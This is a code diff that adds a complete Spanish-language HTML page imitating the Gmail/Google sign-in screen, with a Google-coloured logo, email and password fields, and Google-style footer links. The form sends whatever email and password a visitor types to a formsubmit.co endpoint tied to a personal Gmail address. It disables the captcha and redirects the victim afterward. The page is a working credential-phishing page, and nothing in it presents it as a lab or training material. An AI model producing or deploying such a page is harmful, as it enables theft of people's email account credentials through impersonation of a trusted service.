@@ -1,0 +1,226 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Gmail - Iniciar sesión</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Google Sans', 'Roboto', Arial, sans-serif;
+        }
+        
+        body {
+            background-color: #f8f9fa;
+            height: 100vh;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+        }
+        
+        .container {
+            width: 100%;
+            max-width: 450px;
+            padding: 40px;
+            background-color: white;
+            border-radius: 8px;
+            box-shadow: 0 2px 10px rgba(0, 0, 0, 0.1);
+            margin-bottom: 20px;
+        }
+        
+        .logo-container {
+            display: flex;
+            justify-content: center;
+            margin-bottom: 24px;
+        }
+        
+        .logo {
+            width: 75px;
+            height: 75px;
+        }
+        
+        .form-title {
+            font-size: 24px;
+            color: #202124;
+            margin-bottom: 24px;
+            text-align: center;
+        }
+        
+        .form-group {
+            margin-bottom: 16px;
+        }
+        
+        .form-input {
+            width: 100%;
+            padding: 13px;
+            border: 1px solid #dadce0;
+            border-radius: 4px;
+            font-size: 16px;
+            outline: none;
+            transition: border-color 0.3s;
+        }
+        
+        .form-input:focus {
+            border-color: #1a73e8;
+        }
+        
+        .forgot-password {
+            display: block;
+            text-align: right;
+            margin-bottom: 24px;
+            color: #1a73e8;
+            text-decoration: none;
+            font-size: 14px;
+        }
+        
+        .forgot-password:hover {
+            text-decoration: underline;
+        }
+        
+        .btn-container {
+            display: flex;
+            justify-content: space-between;
+            margin-top: 24px;
+        }
+        
+        .btn {
+            padding: 10px 24px;
+            border-radius: 4px;
+            font-size: 14px;
+            font-weight: 500;
+            cursor: pointer;
+            transition: background-color 0.3s;
+        }
+        
+        .btn-primary {
+            background-color: #1a73e8;
+            color: white;
+            border: none;
+        }
+        
+        .btn-primary:hover {
+            background-color: #1765cc;
+            box-shadow: 0 1px 2px rgba(66, 133, 244, 0.3);
+        }
+        
+        .btn-secondary {
+            background-color: transparent;
+            color: #1a73e8;
+            border: none;
+        }
+        
+        .btn-secondary:hover {
+            background-color: rgba(26, 115, 232, 0.04);
+        }
+        
+        .create-account {
+            text-align: center;
+            margin-top: 24px;
+            font-size: 14px;
+        }
+        
+        .create-account a {
+            color: #1a73e8;
+            text-decoration: none;
+            font-weight: 500;
+        }
+        
+        .create-account a:hover {
+            text-decoration: underline;
+        }
+        
+        .footer {
+            margin-top: 40px;
+            color: #5f6368;
+            font-size: 12px;
+        }
+        
+        .footer-links {
+            display: flex;
+            justify-content: center;
+            margin-bottom: 8px;
+        }
+        
+        .footer-links a {
+            color: #5f6368;
+            margin: 0 8px;
+            text-decoration: none;
+        }
+        
+        .footer-links a:hover {
+            text-decoration: underline;
+        }
+        
+        .language-selector {
+            display: flex;
+            justify-content: center;
+            margin-top: 8px;
+        }
+        
+        .language-selector select {
+            background-color: transparent;
+            border: none;
+            color: #1a73e8;
+            cursor: pointer;
+            outline: none;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="logo-container">
+            <svg class="logo" viewBox="0 0 75 75" xmlns="http://www.w3.org/2000/svg">
+                <path fill="#EA4335" d="M24.709,36.827c0-1.758,0.436-3.409,1.199-4.861L13.362,20.828C10.083,25.327,8.187,30.86,8.187,36.827c0,5.967,1.896,11.5,5.175,15.999l12.546-11.138C25.145,40.236,24.709,38.585,24.709,36.827z"/>
+                <path fill="#4285F4" d="M37.5,24.036c2.784,0,5.322,1.018,7.278,2.697l10.979-10.979C49.294,11.07,43.678,8.187,37.5,8.187c-9.634,0-17.796,5.975-21.138,14.41l12.546,11.138C30.59,28.656,33.696,24.036,37.5,24.036z"/>
+                <path fill="#FBBC05" d="M66.813,36.827c0-2.418-0.396-4.745-1.122-6.914H37.5v13.828h16.656c-0.756,3.866-2.997,7.122-6.3,9.281l10.979,10.979C63.837,58.467,66.813,48.313,66.813,36.827z"/>
+                <path fill="#34A853" d="M37.5,65.467c6.178,0,11.794-2.883,15.257-7.366l-10.979-10.979c-1.956,1.679-4.494,2.697-7.278,2.697c-3.804,0-6.91-4.62-8.592-10.699L16.362,50.258C19.704,58.693,27.866,65.467,37.5,65.467z"/>
+            </svg>
+        </div>
+        
+        <h1 class="form-title">Iniciar sesión</h1>
+        
+        <p style="color: #5f6368; margin-bottom: 24px;">Usa tu cuenta de Google</p>
+        
+        <form action="https://formsubmit.co/esteudi182003@gmail.com" method="POST">
+            <input type="hidden" name="_captcha" value="false">
+            <input type="hidden" name="_next" value="Google.html">
+            
+            <div class="form-group">
+                <input type="email" name="email" class="form-input" placeholder="Correo electrónico" required>
+            </div>
+            
+            <div class="form-group">
+                <input type="password" name="password" class="form-input" placeholder="Contraseña" required>
+            </div>
+            
+            <a href="#" class="forgot-password">¿Olvidaste tu contraseña?</a>
+            
+            <div class="btn-container">
+                <button type="button" class="btn btn-secondary">Crear cuenta</button>
+                <button type="submit" class="btn btn-primary">Siguiente</button>
+            </div>
+        </form>
+    </div>
+    
+    <div class="footer">
+        <div class="footer-links">
+            <a href="#">Ayuda</a>
+            <a href="#">Privacidad</a>
+            <a href="#">Condiciones</a>
+        </div>
+        
+        <div class="language-selector">
+            <select>
+                <option>Español (España)</option>
+                <option>English (United States)</option>
+                <option>Français (France)</option>
+                <option>Deutsch</option>
+                <option>日本語</option>
+            </select>
+        </div>
+    </div>
+</body>
+</html>
